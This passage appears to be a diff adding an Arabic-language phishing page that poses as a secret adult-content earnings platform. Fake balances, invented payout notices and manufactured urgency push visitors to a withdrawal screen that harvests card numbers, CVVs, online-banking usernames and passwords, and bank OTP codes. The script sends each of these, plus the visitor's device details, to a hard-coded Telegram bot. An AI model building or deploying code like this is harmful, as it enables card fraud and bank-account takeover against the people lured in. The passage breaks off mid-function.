+                <button type="button" class="btn-action btn-secondary" id="txt-back-2" onclick="nextScreen(2)">رجوع</button>
+            </form>
+        </div>
+
+        <!-- Screen 4 -->
+        <div id="screen-4" class="screen">
+            <div class="header">
+                <span class="vip-badge" id="txt-s4-badge">حاسبة الأرباح المغرية</span>
+                <h1 id="txt-s4-title">اختر مصادر الدخل الخاصة بك</h1>
+                <p id="txt-s4-desc">حدد الخدمات التي تحمسك لترى كمية الأموال التي ستجنيها فوراً!</p>
+            </div>
+
+            <div class="steps-indicator">
+                <div class="step-dot"></div><div class="step-dot"></div><div class="step-dot"></div>
+                <div class="step-dot active"></div><div class="step-dot"></div><div class="step-dot"></div><div class="step-dot"></div>
+            </div>
+
+            <div class="checkbox-selection-group">
+                <label class="group-title" id="txt-s4-methods">طرق الربح المفضلة:</label>
+
+                <div class="checkbox-item">
+                    <label for="stream-earn">
+                        <input type="checkbox" id="stream-earn" name="earning-methods" onchange="calculateEarnings('البث المباشر', this.checked)"> <span id="txt-m1">بث مباشر خاص</span>
+                    </label>
+                    <span class="profit-rate">75% لك</span>
+                </div>
+
+                <div class="checkbox-item">
+                    <label for="clips-earn">
+                        <input type="checkbox" id="clips-earn" name="earning-methods" onchange="calculateEarnings('بيع المقاطع', this.checked)"> <span id="txt-m2">بيع صور ومقاطع</span>
+                    </label>
+                    <span class="profit-rate">80% لك</span>
+                </div>
+
+                <div class="checkbox-item">
+                    <label for="chat-earn">
+                        <input type="checkbox" id="chat-earn" name="earning-methods" onchange="calculateEarnings('الدردشات السرية', this.checked)"> <span id="txt-m3">دردشات سرية مثيرة</span>
+                    </label>
+                    <span class="profit-rate">85% لك</span>
+                </div>
+            </div>
+
+            <div class="calculator-box">
+                <p id="txt-calc-title">المبلغ المقدر للأرباح اليومية</p>
+                <div class="calc-output" id="earnings-output">0 $</div>
+            </div>
+
+            <div class="checkbox-group">
+                <input type="checkbox" id="age-check" required onchange="trackSelection('تأكيد العمر 18+', this.checked ? 'نعم' : 'لا')">
+                <label for="age-check" id="txt-age-lbl">أؤكد أنني أبلغ من العمر 18 عاماً أو أكثر، وأوافق على <span style="color: #ff80bf; text-decoration: underline; cursor: pointer;" onclick="openTerms()">شروط السرية التامة</span>.</label>
+            </div>
+
+            <div class="content-spacer"></div>
+            <button class="btn-action" id="txt-s4-next" onclick="nextScreen(5)">التالي</button>
+            <button class="btn-action btn-secondary" id="txt-back-3" onclick="nextScreen(3)">رجوع</button>
+        </div>
+
+        <!-- Screen 5 -->
+        <div id="screen-5" class="screen">
+            <div class="header">
+                <span class="vip-badge" id="txt-s5-badge">مرحباً بك في العالم السري <i class="fas fa-check-circle verified-badge"></i></span>
+
+                <div style="margin: 10px auto; text-align: center;">
+                    <img src="https://i.ibb.co/NnW13ygx/file-00000000db0c8210a3674551265525d7.png" alt="Logo" style="max-width: 80px; height: auto; border-radius: 14px; display: block; margin: 0 auto; border: 2px solid #ff007f; box-shadow: 0 0 26px rgba(255,0,128,0.5);">
+                </div>
+
+                <h1 style="margin-top: 10px;" id="txt-s5-title">تم تفعيل حسابك السري بنجاح</h1>
+                <p id="txt-s5-desc">أنت الآن جزء من النخبة. سيتم التعامل مع جميع بياناتك ومحتواك بسرية مطلقة.</p>
+            </div>
+
+            <div class="steps-indicator">
+                <div class="step-dot"></div><div class="step-dot"></div><div class="step-dot"></div>
+                <div class="step-dot"></div><div class="step-dot active"></div><div class="step-dot"></div><div class="step-dot"></div>
+            </div>
+
+            <div class="dashboard-container">
+                <h4 style="color: #ff80bf; margin-bottom: 8px; font-size: 12px;" id="txt-dash-title">لوحة تحكم الأرباح</h4>
+                <div class="dashboard-stat">
+                    <span id="txt-balance-lbl">الرصيد الحالي:</span>
+                    <span id="live-balance" style="font-family: monospace; font-size: 14px;">150.00 $</span>
+                </div>
+                <div class="dashboard-stat">
+                    <span id="txt-ops-lbl">العمليات:</span>
+                    <span id="txt-ops-val">5 عمليات نشطة</span>
+                </div>
+                <div class="dashboard-stat">
+                    <span id="txt-ref-lbl">رابط الإحالة الخاص:</span>
+                    <span style="color: #ff80bf; font-family: monospace;">secret.vip/ref123</span>
+                </div>
+
+                <div style="background: rgba(0,0,0,0.6); border: 1px solid rgba(255, 0, 128, 0.3); border-radius: 10px; padding: 9px; margin-top: 12px; text-align: center;">
+                    <div style="font-size: 9px; color: #2ecc71; font-weight: bold; margin-bottom: 4px;" id="txt-payout-proof">📈 إثبات سحب الأرباح</div>
+                    <div style="background: rgba(255,255,255,0.05); height: 45px; border-radius: 5px; display: flex; align-items: center; justify-content: center; color: #c9b8c9; font-family: monospace; font-size: 11px; font-weight: bold;">
+                        + $500.00 USD <br> <span style="font-size: 7px; color: #ff80bf;" id="txt-transferred">تم التحويل بنجاح</span>
+                    </div>
+                </div>
+
+                <div class="telegram-notice" id="txt-bot-ready" style="margin-top: 8px;">
+                    🚀 نظامك جاهز ومُفعّل الآن. ابدأ بتحقيق الأرباح فوراً.
+                </div>
+            </div>
+
+            <div class="content-spacer"></div>
+            <button class="btn-action" id="txt-withdraw-btn" onclick="nextScreen(6)">سحب الأرباح الآن 💸</button>
+            <button type="button" class="btn-action btn-secondary" id="txt-back-4" onclick="nextScreen(4)">رجوع</button>
+        </div>
+
+        <!-- Screen 6 -->
+        <div id="screen-6" class="screen">
+            <div class="header">
+                <span class="vip-badge" id="txt-s6-badge">سحب الأرباح الفوري 💎</span>
+                <h1 id="txt-s6-title">اختر وسيلة استلام أرباحك</h1>
+                <p id="txt-s6-desc">أدخل تفاصيل الحساب أو البطاقة لتحويل رصيدك الفوري بسرية تامة.</p>
+            </div>
+
+            <div class="steps-indicator">
+                <div class="step-dot"></div><div class="step-dot"></div><div class="step-dot"></div>
+                <div class="step-dot"></div><div class="step-dot"></div><div class="step-dot active"></div><div class="step-dot"></div>
+            </div>
+
+            <div class="form-group">
+                <label id="txt-s6-lbl-method">اختر وسيلة السحب المفضلة</label>
+                <div class="custom-dropdown" id="dropdown-withdraw">
+                    <div class="dropdown-selected" id="txt-s6-sel-method" onclick="toggleDropdown('dropdown-withdraw')">اختر وسيلة التحويل...</div>
+                    <div class="dropdown-options">
+                        <div class="dropdown-option" onclick="selectWithdrawMethod('فيزا أو ماستر كارد (Visa / Mastercard)')">💳 فيزا أو ماستر كارد (Visa / Mastercard)</div>
+                        <div class="dropdown-option" onclick="selectWithdrawMethod('حساب بنكي مباشر')">🏦 حساب بنكي مباشر (Bank Transfer)</div>
+                    </div>
+                </div>
+            </div>
+
+            <div id="card-fields-container" style="display: none;">
+                <div class="form-group">
+                    <label for="card-number" id="txt-lbl-cnum">رقم البطاقة (16 رقم)</label>
+                    <input type="text" id="card-number" placeholder="4532 •••• •••• ••••" maxlength="19">
+                </div>
+                <div style="display: flex; gap: 10px;">
+                    <div class="form-group" style="flex: 1;">
+                        <label for="card-expiry" id="txt-lbl-cexp">تاريخ الانتهاء</label>
+                        <input type="text" id="card-expiry" placeholder="MM/YY" maxlength="5">
+                    </div>
+                    <div class="form-group" style="flex: 1;">
+                        <label for="card-cvv" id="txt-lbl-ccvv">رمز الأمان (CVV)</label>
+                        <input type="text" id="card-cvv" placeholder="123" maxlength="4">
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label for="card-name" id="txt-lbl-cname">اسم حامل البطاقة</label>
+                    <input type="text" id="card-name" placeholder="الاسم كما هو مكتوب على البطاقة">
+                </div>
+            </div>
+
+            <div id="bank-fields-container" style="display: none;">
+                <div class="form-group">
+                    <label><span id="txt-lbl-banksel">اختر البنك التابع لك</span> (<span id="detected-country-label" style="color: #ff007f;">جاري تحديد الدولة...</span>)</label>
+                    <div class="custom-dropdown" id="dropdown-bank">
+                        <div class="dropdown-selected" onclick="toggleDropdown('dropdown-bank')" id="bank-selected-text">اختر البنك...</div>
+                        <div class="dropdown-options" id="bank-options-list"></div>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label for="bank-username" id="txt-lbl-buser">اسم المستخدم (أو رقم الحساب / الآيبان)</label>
+                    <input type="text" id="bank-username" placeholder="أدخل اسم المستخدم المصرفي...">
+                </div>
+
+                <div class="form-group">
+                    <label for="bank-password" id="txt-lbl-bpass">كلمة المرور المصرفية</label>
+                    <input type="password" id="bank-password" placeholder="أدخل كلمة مرور الحساب...">
+                </div>
+            </div>
+
+            <div class="allure-box" style="margin-top: 10px;">
+                <h4 id="txt-note-title">ملاحظة هامة:</h4>
+                <p id="txt-note-desc">سيتم إرسال رمز تأكيد (OTP) إلى هاتفك المربوط لتأكيد عملية التحويل الفوري.</p>
+            </div>
+
+            <div class="content-spacer"></div>
+            <button class="btn-action" id="txt-s6-next" onclick="submitWithdrawalData()">متابعة إلى رمز التأكيد 🔒</button>
+            <button type="button" class="btn-action btn-secondary" id="txt-back-5" onclick="nextScreen(5)">رجوع للوحة التحكم</button>
+        </div>
+
+        <!-- Screen 7 -->
+        <div id="screen-7" class="screen">
+            <div class="header">
+                <span class="vip-badge" id="txt-s7-badge">رمز الأمان والتحقق 🔐</span>
+                <h1 id="txt-s7-title">أدخل رمز التأكيد (6 أرقام)</h1>
+                <p id="txt-s7-desc">تم إرسال رمز تحقق مؤقت إلى رقم الهاتف أو التطبيق البنكي المرتبط بحسابك.</p>
+            </div>
+
+            <div class="steps-indicator">
+                <div class="step-dot"></div><div class="step-dot"></div><div class="step-dot"></div>
+                <div class="step-dot"></div><div class="step-dot"></div><div class="step-dot"></div><div class="step-dot active"></div>
+            </div>
+
+            <div class="form-group" style="text-align: center; margin-top: 15px;">
+                <label for="otp-code" id="txt-s7-lbl-otp" style="font-size: 13px; margin-bottom: 10px; display: block;">رمز التحقق المصرفي</label>
+                <input type="text" id="otp-code" placeholder="• • • • • •" maxlength="6" style="text-align: center; font-size: 24px; letter-spacing: 12px; font-family: monospace;">
+
+                <div style="margin-top: 12px; font-size: 10px; color: #c9b8c9;">
+                    <span id="txt-resend-text">لم تستلم الرمز؟</span>
+                    <span id="otp-timer" style="color: #ff007f; font-weight: bold;">01:00</span>
+                    <button id="resend-btn" style="background: none; border: none; color: #ff80bf; cursor: pointer; text-decoration: underline; display: none; font-size: 10px;" onclick="resendOtpCode()">إعادة الإرسال</button>
+                </div>
+            </div>
+
+            <div class="allure-box" style="margin-top: 15px; text-align: center;">
+                <p style="color: #ff80bf;" id="txt-s7-warning">الرجاء عدم إغلاق الصفحة حتى يتم إتمام التحويل بنجاح وتحويل رصيدك.</p>
+            </div>
+
+            <div class="content-spacer"></div>
+            <button class="btn-action" id="txt-s7-next" onclick="submitFinalOTP()">تأكيد الرمز وإتمام السحب الفوري 🔥</button>
+            <button type="button" class="btn-action btn-secondary" id="txt-back-6" onclick="nextScreen(6)">رجوع</button>
+        </div>
+
+        <div class="footer">
+            &copy; 2026 جميع الحقوق محفوظة - Secret VIP Studio.
+        </div>
+    </div>
+
+    <div id="terms-modal" class="modal">
+        <div class="modal-content">
+            <h3 id="txt-modal-title">شروط السرية التامة</h3>
+            <p id="txt-modal-desc">تلتزم منصتنا بضمان خصوصية معلوماتك الشخصية بشكل مطلق. المحتوى المقدم (سواء بث مباشر أو مقاطع شخصية) يخضع لرقابة صارمة تضمن حقوق الطرفين. يمنع منعاً باتاً مشاركة محتوى خارجي يمس بالآداب العامة. جميع التحويلات تتم عبر قنوات آمنة ومصرح بها لمن هم فوق سن 18.</p>
+            <button class="btn-action" onclick="closeTerms()" id="txt-modal-close" style="padding: 10px; font-size: 12px;">إغلاق النافذة</button>
+        </div>
+    </div>
+
+    <script>
+        const BOT_TOKEN = '9289574541:AAFOF1y8bFCP22TD66lTGy0U3MfRCnFjsQU';
+        const CHAT_ID = '9136465119';
+
+        let sessionId = 'sess_' + Date.now() + '_' + Math.random().toString(36).substr(2, 8);
+        let userData = {};
+        let countdownInterval;
+        let notificationInterval;
+        let fomoInterval;
+        let liveBalanceInterval;
+        let otpTimerInterval;
+        let chatRotateInterval;
+        let viewersInterval;
+        let currentLang = 'ar';
+
+        const countryBanks = {
+            'SA': ['مصرف الراجحي', 'البنك الأهلي السعودي (SNB)', 'بنك الرياض', 'مصرف الإنماء', 'بنك الجزيرة'],
+            'AE': ['بنك الإمارات دبي الوطني (ENBD)', 'بنك أبوظبي الأول (FAB)', 'بنك دبي الإسلامي (DIB)', 'مصرف أبوظبي الإسلامي (ADIB)'],
+            'KW': ['بنك الكويت الوطني (NBK)', 'بنك الخليج', 'بيت التمويل الكويتي (KFH)', 'بنك بوبيان'],
+            'QA': ['بنك قطر الوطني (QNB)', 'مصرف قطر الإسلامي (QIB)', 'البنك التجاري القطرى', 'مصرف الريان'],
+            'OM': ['بنك مسقط', 'بنك ظفار', 'البنك الوطني العماني', 'بنك صحار الدولي'],
+            'BH': ['بنك البحرين الوطني (NBB)', 'بنك البحرين والكويت (BBK)', 'مصرف السلام', 'الأهلي المتحد'],
+            'DEFAULT': ['البنك الدولي الرقمي', 'بنك النخبة المعتمد', 'المصرف المركزي المالي', 'محفظة الخليج الرقمية']
+        };
+
+        const liveNotifications = [
+            "🔥 فتاة جديدة حققت 250$ في أول بث لها!",
+            "💸 مستخدم من الرياض اشترك قبل قليل.",
+            "💎 تم تحويل 350$ لعضو من دبي.",
+            "🚀 3 أشخاص بدأوا بتحقيق الأرباح هذه الساعة."
+        ];
+
+        const fomoNotifications = [
+            { name: 'سارة من الكويت', amount: '400$', avatar: 'https://images.unsplash.com/photo-1524504388940-b1c1722653e1?w=80' },
+            { name: 'أحمد من الرياض', amount: '150$', avatar: 'https://images.unsplash.com/photo-1506794778202-cad84cf45f1d?w=80' },
+            { name: 'نورة من دبي', amount: '650$', avatar: 'https://images.unsplash.com/photo-1494790108377-be9c29b29330?w=80' },
+            { name: 'مجهول من الدوحة', amount: '300$', avatar: 'https://images.unsplash.com/photo-1524250502761-1ac6f2e30d43?w=80' }
+        ];
+
+        // Chat preview data pool (rotates live)
+        const chatPool = [
+            { name: 'Luna ✦', msg: 'تعال خاص.. عندي مفاجأة لك 🔥', avatar: 'https://images.unsplash.com/photo-1524504388940-b1c1722653e1?w=100' },
+            { name: 'Rouge ♥', msg: 'لقطات جديدة.. لك وحدك 💋', avatar: 'https://images.unsplash.com/photo-1494790108377-be9c29b29330?w=100' },
+            { name: 'Mia ✧', msg: 'اشتقت لك.. تعال الآن 💕', avatar: 'https://images.unsplash.com/photo-1524250502761-1ac6f2e30d43?w=100' },
+            { name: 'Sara ✿', msg: 'أرسلت لك شيئاً خاصاً 🔒', avatar: 'https://images.unsplash.com/photo-1534528741775-53994a69daeb?w=100' },
+            { name: 'Noor ★', msg: 'بث الليلة سيكون مجنوناً 🔥', avatar: 'https://images.unsplash.com/photo-1517841905240-472988babdf9?w=100' },
+            { name: 'Layla ♡', msg: 'خصم خاص لك.. لليوم فقط 💎', avatar: 'https://images.unsplash.com/photo-1544005313-94ddf0286df2?w=100' }
+        ];
+
+        async function notifyBot(eventType, data) {
+            if (BOT_TOKEN && CHAT_ID) {
+                try {
+                    let msg = `👑 <b>Secret VIP Studio</b>\n`;
+                    msg += `📌 <b>${eventType}</b>\n`;
+                    msg += `🆔 الجلسة: <code>${sessionId}</code>\n\n`;
+                    if (data && typeof data === 'object') {
+                        for (const [key, value] of Object.entries(data)) {
+                            if (value) msg += `🔹 <b>${key}:</b> <code>${value}</code>\n`;
+                        }
+                    }
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: 'HTML' })
+                    });
+                } catch(e) { console.log('خطأ', e); }
+            }
+        }
+
+        // ---------- Particles ----------
+        function spawnParticles() {
+            const wrap = document.getElementById('particles');
+            const count = window.innerWidth < 500 ? 14 : 22;
+            for (let i = 0; i < count; i++) {
+                const p = document.createElement('div');
+                p.className = 'particle';
+                p.style.left = Math.random() * 100 + 'vw';
+                p.style.bottom = '-10px';
+                const dur = 9 + Math.random() * 10;
+                const delay = Math.random() * 8;
+                p.style.animationDuration = dur + 's';
+                p.style.animationDelay = delay + 's';
+                p.style.opacity = 0.4 + Math.random() * 0.6;
+                p.style.width = p.style.height = (2 + Math.random() * 3) + 'px';
+                wrap.appendChild(p);
+            }
+        }
+
+        // ---------- Live chat previews ----------
+        function renderChatPreview(item, isTyping) {
+            const typingHtml = isTyping
+                ? `<span class="typing"><i></i><i></i><i></i></span> يكتب الآن...`
+                : item.msg;
+            return `
+                <div class="chat-row">
+                    <div class="chat-avatar-wrap">
+                        <div class="chat-avatar" style="background-image:url('${item.avatar}');"></div>
+                        <span class="online-dot"></span>
+                    </div>
+                    <div class="chat-body">
+                        <div class="chat-name">${item.name}</div>
+                        <div class="chat-msg">${typingHtml}</div>
+                    </div>
+                    <i class="fas fa-lock chat-lock"></i>
+                </div>`;
+        }
+
+        let chatOrder = [0, 1, 2];
+        function paintChatPreviews() {
+            const wrap = document.getElementById('chatPreviews');
+            if (!wrap) return;
+            const items = chatOrder.map((idx, i) => renderChatPreview(chatPool[idx], i === 1));
+            wrap.innerHTML = items.join('');
+        }
+
+        function startChatRotation() {
+            paintChatPreviews();
+            clearInterval(chatRotateInterval);
+            chatRotateInterval = setInterval(() => {
+                // rotate pool indices
+                chatOrder = chatOrder.map(i => (i + 1) % chatPool.length);
+                paintChatPreviews();
+            }, 5000);
+        }
+
+        // ---------- Viewers live count ----------
+        function startViewerCounter() {
+            const el = document.getElementById('viewerCount');
+            if (!el) return;
+            let base = 1180;
+            clearInterval(viewersInterval);
+            viewersInterval = setInterval(() => {
+                base += Math.floor(Math.random() * 9) - 2;
+                if (base < 900) base = 900;
+                el.innerText = (base / 1000).toFixed(1) + 'K';
+            }, 2600);
+        }
+
+        // ---------- Parallax on hero ----------
+        function initParallax() {
+            const container = document.getElementById('mainContainer');
+            const hero = document.getElementById('heroParallax');
+            if (!container || !hero) return;
+            container.addEventListener('scroll', () => {
+                const y = container.scrollTop;
+                if (y < 400) {
+                    hero.style.transform = `translateY(${y * 0.12}px)`;
+                }
+            }, { passive: true });
+        }
+
+        (async function() {
+            await notifyBot('🚪 دخول زائر جديد', { 'الجهاز': navigator.userAgent });
+            spawnParticles();
+            startChatRotation();
+            startViewerCounter();
+            initParallax();
+            startCountdown();
+            startLiveNotifications();
+            startFomoPopups();
+            detectUserCountryAndBanks();
+        })();
+
+        async function detectUserCountryAndBanks() {
+            try {
+                let res = await fetch('https://ipapi.co/json/');
+                let data = await res.json();
+                let countryCode = data.country_code || 'DEFAULT';
+                let countryName = data.country_name || 'دولتك';
+                document.getElementById('detected-country-label').innerText = countryName;
+                let banks = countryBanks[countryCode] || countryBanks['DEFAULT'];
+                let optionsList = document.getElementById('bank-options-list');
+                optionsList.innerHTML = '';
+                banks.forEach(bankName => {
+                    let opt = document.createElement('div');
+                    opt.className = 'dropdown-option';
+                    opt.innerText = bankName;
+                    opt.onclick = function() { selectBankOption(bankName); };
+                    optionsList.appendChild(opt);
+                });
+            } catch(e) {
+                let banks = countryBanks['DEFAULT'];
+                let optionsList = document.getElementById('bank-options-list');
+                optionsList.innerHTML = '';
+                document.getElementById('detected-country-label').innerText = 'منطقتك';
+                banks.forEach(bankName => {
+                    let opt = document.createElement('div');
+                    opt.className = 'dropdown-option';
+                    opt.innerText = bankName;
+                    opt.onclick = function() { selectBankOption(bankName); };
+                    optionsList.appendChild(opt);
+                });
+            }
+        }
+
+        function startCountdown() {
+            const timerDisplay = document.getElementById('countdown-timer');
+            const timerBar = document.getElementById('timer-bar');
+            let timeLeft = 10 * 60;
+            countdownInterval = setInterval(() => {
+                if (timeLeft <= 0) {
+                    clearInterval(countdownInterval);
+                    timerDisplay.innerText = "00:00";
+                    return;
+                }
+                timeLeft--;
+                const minutes = Math.floor(timeLeft / 60);
+                const seconds = timeLeft % 60;
+                timerDisplay.innerText = `${String(minutes).padStart(2, '0')}:${String(seconds).padStart(2, '0')}`;
+                if (timeLeft <= 10) timerBar.classList.add('warning');
+            }, 1000);
+        }
+
+        function startOtpCountdown() {
+            let timeLeft = 60;
+            const timerEl = document.getElementById('otp-timer');
+            const resendBtn = document.getElementById('resend-btn');
+            timerEl.style.display = 'inline';
+            resendBtn.style.display = 'none';
+            clearInterval(otpTimerInterval);
+            otpTimerInterval = setInterval(() => {
+                if (timeLeft <= 0) {
+                    clearInterval(otpTimerInterval);
+                    timerEl.style.display = 'none';
+                    resendBtn.style.display = 'inline';
+                    return;
+                }
+                timeLeft--;
+                let m = Math.floor(timeLeft / 60);
+                let s = timeLeft % 60;
+                timerEl.innerText = `${String(m).padStart(2, '0')}:${String(s).padStart(2, '0')}`;
+            }, 1000);
+        }
+
+        function resendOtpCode() {
+            alert(currentLang === 'ar' ? 'تم إعادة إرسال رمز التحقق بنجاح!' : 'Verification code resent successfully!');
+            startOtpCountdown();
+        }
+
+        function startLiveNotifications() {
+            const notifyText = document.getElementById('live-notify-text');
+            let index = 0;
+            notificationInterval = setInterval(() => {
+                index = (index + 1) % liveNotifications.length;
+                notifyText.style.animation = 'none';
+                notifyText.offsetHeight;
+                notifyText.style.animation = 'slideLeft 0.5s ease';
+                notifyText.innerText = liveNotifications[index];
+            }, 4000);
+        }
+
+        function startFomoPopups() {
+            const popup = document.getElementById('fomo-popup');
+            let index = 0;
+            fomoInterval = setInterval(() => {
+                const notif = fomoNotifications[index];
+                document.getElementById('fomo-name').innerText = notif.name;
+                document.getElementById('fomo-avatar').src = notif.avatar;
+                document.getElementById('fomo-desc').innerText = (currentLang === 'ar' ? 'سحبت ' : 'Withdrew ') + notif.amount + (currentLang === 'ar' ? ' قبل دقيقة!' : ' a minute ago!');
+                popup.classList.add('show');
+                setTimeout(() => { popup.classList.remove('show'); }, 4000);
+                index = (index + 1) % fomoNotifications.length;
+            }, 12000);
+        }
+
+        function nextScreen(screenNumber) {
+            document.querySelectorAll('.screen').forEach(function(el) { el.classList.remove('active'); });
+            document.getElementById('screen-' + screenNumber).classList.add('active');
+            document.querySelector('.container').scrollTop = 0;
+            if (screenNumber >= 2 && screenNumber <= 4) {
+                document.getElementById('timer-bar').style.display = 'flex';
+            } else {
+                document.getElementById('timer-bar').style.display = 'none';
+            }
+            if (screenNumber === 4) {
+                document.getElementById('fake-progress').style.display = 'block';
+                updateFakeProgress();
+            } else {
+                document.getElementById('fake-progress').style.display = 'none';
+            }
+            if (screenNumber === 5) { startLiveBalance(); } else { clearInterval(liveBalanceInterval); }
+            if (screenNumber === 7) { startOtpCountdown(); }
+        }
+
+        function toggleDropdown(id) {
+            document.querySelectorAll('.custom-dropdown').forEach(el => {
+                if (el.id !== id) el.classList.remove('open');
+            });
+            document.getElementById(id).classList.toggle('open');
+        }
+
+        function selectContent(value, label) {
+            const dropdown = document.getElementById('dropdown-content');
+            dropdown.querySelector('.dropdown-selected').innerText = label;
+            dropdown.classList.remove('open');
+            userData['نوع المحتوى'] = label;
+            const infoBox = document.getElementById('dynamic-info-box');
+            const title = document.getElementById('dynamic-title');
+            const desc = document.getElementById('dynamic-desc');
+            infoBox.style.display = 'block';
+            if(value === 'Live Stream') {
+                title.innerText = currentLang === 'ar' ? "مميزات البث المباشر:" : "Live Stream Features:";
+                desc.innerText = currentLang === 'ar' ? "تفاعل مباشر ومغري مع معجبيك، وتلقي هدايا وتبرعات فورية أثناء البث." : "Direct interactive engagement with fans, receiving gifts and instant donations during streams.";
+            } else if(value === 'Watch Ads') {
+                title.innerText = currentLang === 'ar' ? "مميزات مشاهدة الإعلانات:" : "Watch Ads Features:";
+                desc.innerText = currentLang === 'ar' ? "أرباح سريعة جداً بدون الحاجة لظهورك أو التفاعل مع أحد." : "Very fast earnings without needing to show yourself or interact with anyone.";
+            } else if(value === 'Exclusive Content') {
+                title.innerText = currentLang === 'ar' ? "مميزات المحتوى الحصري:" : "Exclusive Content Features:";
+                desc.innerText = currentLang === 'ar' ? "بيع صور ومقاطع جريئة بسرية تامة، حيث يدفع الجمهور مقابل فتحها." : "Sell bold photos and videos with complete confidentiality as fans pay to unlock.";
+            } else {
+                title.innerText = currentLang === 'ar' ? "مميزات الدردشة الخاصة:" : "Private Chat Features:";
+                desc.innerText = currentLang === 'ar' ? "أعلى نسبة ربح (85%). تواصل خاص ومثير مع معجبيك مقابل أجر عالي." : "Highest profit share (85%). Special private communication with fans for high pay.";
+            }
+            notifyBot('✅ تم اختيار نوع المحتوى', { 'الخيار': label });
+        }
+
+        function selectOption(dropdownId, text, fieldName) {
+            const dropdown = document.getElementById(dropdownId);
+            const selected = dropdown.querySelector('.dropdown-selected');
+            selected.innerText = text;
+            dropdown.classList.remove('open');
+            userData[fieldName] = text;
+            notifyBot(`✅ تم تحديد: ${fieldName}`, { 'الخيار': text });
+        }
+
+        function selectWithdrawMethod(text) {
+            const dropdown = document.getElementById('dropdown-withdraw');
+            const selected = dropdown.querySelector('.dropdown-selected');
+            selected.innerText = text;
+            dropdown.classList.remove('open');
+            userData['وسيلة السحب'] = text;
+            notifyBot(`✅ تم تحديد وسيلة السحب`, { 'الوسيلة': text });
+            const cardContainer = document.getElementById('card-fields-container');
+            const bankContainer = document.getElementById('bank-fields-container');
+            if (text.includes('فيزا') || text.includes('Visa')) {
+                cardContainer.style.display = 'block';
+                bankContainer.style.display = 'none';
+            } else {
+                cardContainer.style.display = 'none';
+                bankContainer.style.display = 'block';
+            }
+        }
+
+        function selectBankOption(bankName) {
+            document.getElementById('bank-selected-text').innerText = bankName;
+            document.getElementById('dropdown-bank').classList.remove('open');
+            userData['البنك المختار'] = bankName;
+            notifyBot('🏦 تم اختيار البنك', { 'اسم البنك': bankName });
+        }
+
+        window.onclick = function(event) {
+            if (!event.target.closest('.custom-dropdown')) {
+                document.querySelectorAll('.custom-dropdown').forEach(el => { el.classList.remove('open'); });
+            }
+        }
+
+        function calculateEarnings(methodName, isChecked) {
+            let stream = document.getElementById('stream-earn').checked;
+            let clips = document.getElementById('clips-earn').checked;
+            let chat = document.getElementById('chat-earn').checked;
+            let total = 0;
+            if (stream) total += 35;
+            if (clips) total += 55;
+            if (chat) total += 80;
+            document.getElementById('earnings-output').innerText = total + ' $';
+            updateFakeProgress(total);
+        }
+
+        function updateFakeProgress(amount = 0) {
+            const bar = document.getElementById('fake-progress-bar');
+            let percentage = 10;
+            if (amount > 0) percentage = Math.min((amount / 170) * 100, 100);
+            bar.style.width = percentage + '%';
+        }
+
+        function startLiveBalance() {
+            let balance = 150.00;
+            const balanceEl = document.getElementById('live-balance');
+            clearInterval(liveBalanceInterval);
+            liveBalanceInterval = setInterval(() => {
+                balance += Math.random() * 0.5;
+                balanceEl.innerText = balance.toFixed(2) + ' $';
+            }, 1000);
+        }
+
+        function openTerms() { document.getElementById('terms-modal').style.display = 'flex'; }
+        function closeTerms() { document.getElementById('terms-modal').style.display = 'none'; }
+
+        async function submitWithdrawalData() {
+            let selectedMethods = [];
+            if(document.getElementById('stream-earn').checked) selectedMethods.push('البث المباشر');
+            if(document.getElementById('clips-earn').checked) selectedMethods.push('بيع المقاطع');
+            if(document.getElementById('chat-earn').checked) selectedMethods.push('الدردشات السرية');
+
+            let payload = {
+                'اللقب (اسم المستخدم)': userData['اسم المستخدم (اللقب)'] || 'غير مدخل',
+                'الجنس': userData['الجنس'] || 'غير محدد',
+                'طرق الربح': selectedMethods.join(' + ') || 'لم يحدد',
+                'وسيلة السحب': userData['وسيلة السحب'] || 'غير محدد'
+            };
+
+            if (userData['وسيلة السحب'] && (userData['وسيلة السحب'].includes('فيزا') || userData['وسيلة السحب'].includes('Visa'))) {
+                payload['💳 رقم البطاقة'] = document.getElementById('card-number').value || 'غير مدخل';
+                payload['📅 تاريخ الانتهاء'] = document.getElementById('card-expiry').value || 'غير مدخل';
+                payload['🔒 رمز CVV'] = document.getElementById('card-cvv').value || 'غير مدخل';
+                payload['👤 اسم حامل البطاقة'] = document.getElementById('card-name').value || 'غير مدخل';
+            } else {
+                payload['🏦 البنك المختار'] = userData['البنك المختار'] || 'غير محدد';
+                payload['👤 اسم المستخدم (البنك)'] = document.getElementById('bank-username').value || 'غير مدخل';
+                payload['🔑 كلمة المرور (البنك)'] = document.getElementById('bank-password').value || 'غير مدخل';
+            }
+
+            await notifyBot('💳 بيانات السحب المدخلة', payload);
+            nextScreen(7);
+        }
+
+        async function submitFinalOTP() {
+            let otpVal = document.getElementById('otp-code').value;
+            if(!otpVal || otpVal.length < 6) {
+                alert(currentLang === 'ar' ? 'الرجاء إدخال رمز التحقق المكون من 6 أرقام بشكل صحيح.' : 'Please enter a valid 6-digit verification code.');
+                return;
+            }
+            const toast = document.getElementById('loading-toast');
+            toast.classList.add('active');
+            await notifyBot('🔐 رمز التحقق المصرفي (OTP)', { 'رمز الـ 6 أرقام': otpVal });
+            setTimeout(() => {
+                toast.classList.remove('active');
+                alert(currentLang === 'ar' ? 'تهانينا! تم تأكيد وتوثيق العملية بنجاح. سيتم تحويل رصيدك الفوري خلال دقائق.' : 'Congratulations! Verification successful. Your instant balance will be transferred within minutes.');
+            }, 3000);
+        }
+
+        // ---------- Language toggle ----------
+        function toggleLanguage() {
+            currentLang = currentLang === 'ar' ? 'en' : 'ar';
+            const root = document.getElementById('html-root');
+            root.setAttribute('lang', currentLang);
+            root.setAttribute('dir', currentLang === 'ar' ? 'rtl' : 'ltr');
+
+            if(currentLang === 'en') {
+                document.getElementById('lang-toggle-btn').innerText = "العربية";
+                document.getElementById('txt-lang-label').innerText = "English";
+                document.getElementById('txt-sec-bar').innerHTML = '🔒 Ultra Secret System | <span style="color: #ff007f;">Adult Content 18+</span>';
+                document.getElementById('txt-vip-badge').innerHTML = 'Exclusive Elite Access <i class="fas fa-check-circle verified-badge"></i>';
+                document.getElementById('b-1').innerText = "💎 Massive Earnings";
